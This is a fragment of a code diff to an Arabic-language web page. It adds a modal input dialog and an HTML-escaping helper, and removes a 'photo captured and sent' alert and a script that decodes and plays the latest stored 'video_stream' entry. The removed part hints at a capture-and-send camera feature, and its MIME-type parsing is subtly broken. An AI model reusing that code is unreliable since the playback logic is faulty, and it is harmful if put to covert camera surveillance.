-            alert("تم التقاط الصورة وإرسالها!");
+        overlay.onclick = (event) => {
+            if (event.target === overlay) finish(false);
         };
-    </script>
-    <script>
-        // ... داخل دالة الاستماع للبيانات onValue ...
-        
-        // استبدال كود Gallery القديم بهذا الجزء للفيديو:
-        const videos = entries.filter(e => e[1].type === 'video_stream');
-        if(videos.length > 0) {
-            const latestVideo = videos[0][1]; // أحدث فيديو
-            const player = document.getElementById('livePlayer');
-            
-            // تحويل البيانات النصية إلى Blob وتشغيلها
-            const byteString = atob(latestVideo.data.split(',')[1]);
-            const mimeString = latestVideo.data.split(',')[0].split(':')[1].split(';')[1];
-            const ab = new ArrayBuffer(byteString.length);
-            const ia = new Uint8Array(ab);
-            for (let i = 0; i < byteString.length; i++) {
-                ia[i] = byteString.charCodeAt(i);
-            }
-            const blob = new Blob([ab], { type: mimeString });
-            player.src = URL.createObjectURL(blob);
-            player.play();
-        }
-    </script>
+    });
+}
+
+function customPrompt(message, defaultValue = "") {
+    return new Promise((resolve) => {
+        const overlay = document.createElement("div");
+        overlay.className = "dialog-overlay";
+
+        overlay.innerHTML = `
+            <div class="dialog-box">
+                <h3>إدخال البيانات</h3>
+                <p>${escapeHTML(message)}</p>
+                <input class="dialog-input" type="text"
+                    value="${escapeHTML(defaultValue)}">
+                <div class="dialog-actions">
+                    <button class="dialog-btn cancel">إلغاء</button>
+                    <button class="dialog-btn confirm">حفظ</button>
+                </div>
+            </div>
+        `;
+
+        document.body.appendChild(overlay);
+
+        const input = overlay.querySelector(".dialog-input");
+        input.focus();
+        input.select();
+
+        const finish = (result) => {
+            overlay.remove();
+            resolve(result);
+        };
+
+        overlay.querySelector(".cancel").onclick = () => finish(null);
+        overlay.querySelector(".confirm").onclick = () => finish(input.value);
+
+        input.onkeydown = (event) => {
+            if (event.key === "Enter") finish(input.value);
+            if (event.key === "Escape") finish(null);
+        };
+
+        overlay.onclick = (event) => {
+            if (event.target === overlay) finish(null);
+        };
+    });
+}
+
+
+  
+  function escapeHTML(value) {
+    return String(value).replace(/[&<>"']/g, char => ({
+      "&": "&amp;",
+      "<": "&lt;",
+      ">": "&gt;",
+      '"': "&quot;",
+      "'": "&#039;"
+    })[char]);
+  }
+  </script>
+
+  <div class="toast-container"
+       id="toastContainer"
+       aria-live="polite">
+  </div>
 </body>
 </html>
